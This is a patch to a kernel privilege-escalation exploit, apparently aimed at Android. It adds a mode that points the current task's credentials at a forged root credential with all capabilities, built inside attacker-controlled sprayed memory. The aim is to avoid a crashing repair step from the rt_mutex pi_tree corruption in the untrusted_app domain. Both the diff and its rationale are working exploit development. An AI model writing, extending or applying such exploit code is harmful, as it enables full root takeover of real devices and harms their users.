@@ -1,0 +1,60 @@
+Subject: [PATCH 0005] W2 mode 3 -- point the cred write at OUR OWN synthetic cred
+
+Why
+---
+The cred swap's value is the GLOBAL init_cred (mode 2).  The pi_tree relink
+therefore runs with `parent == value == init_cred`, which lands `target` at
+`init_cred+8`.  config.h's W2b note names that collateral as the reason the
+installed uid reads back as the pointer high half (0xFFFFFF80) instead of 0 --
+and repairing it costs a SECOND full PI walk (W2b), which is the walk that keeps
+dying in the untrusted_app domain (rt_mutex_adjust_prio_chain+0x1b0).
+
+Mode 3 makes the value `CRED_COPY_OFF` inside our own sprayed page instead.
+`fill_init_cred_copy()` already builds a usable cred there (usage=1 at +0,
+caps all-ones at +48..+87) and is already gated on `pselect_custom_write >= 2`,
+so mode 3 gets it for free -- this patch only adds the missing value path.
+
+With mode 3: task->cred points at a page we own, the relink's parent is that
+same page, and the global init_cred is never written.  W2b becomes unnecessary.
+
+Risk, recorded on purpose
+------------------------
+The cred now lives in an skb frag page.  That page must outlive the session
+(the presteal/sendmsg socket pairs keep it allocated), and `usage=1` is a low
+starting refcount for commit_creds()/copy_creds().  Both are to be measured,
+in the shell domain first.
+
+--- a/src/core/util.c
++++ b/src/core/util.c
+@@ -1493,5 +1493,17 @@
+         fake_right = data_addr(g_init_cred_image);
+-      } else {
++      } else if (pselect_custom_write == 3) {
++        /* MODE 3 -- CRED_COPY.  The value is our OWN synthetic cred at
++         * CRED_COPY_OFF (fill_init_cred_copy(): usage=1, uid=0, caps
++         * all-ones).  With mode 2 the value is the GLOBAL init_cred, so the
++         * pi_tree relink runs with parent == init_cred and lands `target` at
++         * init_cred+8 -- the collateral that forces the W2b repair walk, and
++         * that repair walk is the one that keeps dying in the app domain.
++         * Here parent == value == a page we own, so the relink stays inside
++         * our page and init_cred is never touched: W2b is not needed.
++         * The page must outlive the session (the holding socket pairs keep it
++         * allocated), because task->cred points into it. */
++        fake_right = payload_base + (tcp ? TCP_CRED_COPY_OFF : CRED_COPY_OFF);
++      } else {
+         /* W1 targets the initialized page at base+0x100. */
+         fake_right = base + 0x100;
+       }
+--- a/src/core/main.c
++++ b/src/core/main.c
+@@ -5488,7 +5488,8 @@
+       const char *me = getenv("GHOSTLOCK_W2_MODE");
+       if (me && *me) {
+         int v = (int)strtol(me, NULL, 0);
+-        if (v >= 1 && v <= 2) w2_mode = v;
++        /* 3 = CRED_COPY: the value is our own synthetic cred (patch 0005). */
++        if (v >= 1 && v <= 3) w2_mode = v;
+       }
+-      pr_warning("W2 mode=%d (1 = value is our page, 2 = value is live init_cred)\n", w2_mode);
++      pr_warning("W2 mode=%d (1 = our page, 2 = live init_cred, 3 = our cred copy)\n", w2_mode);
+     }
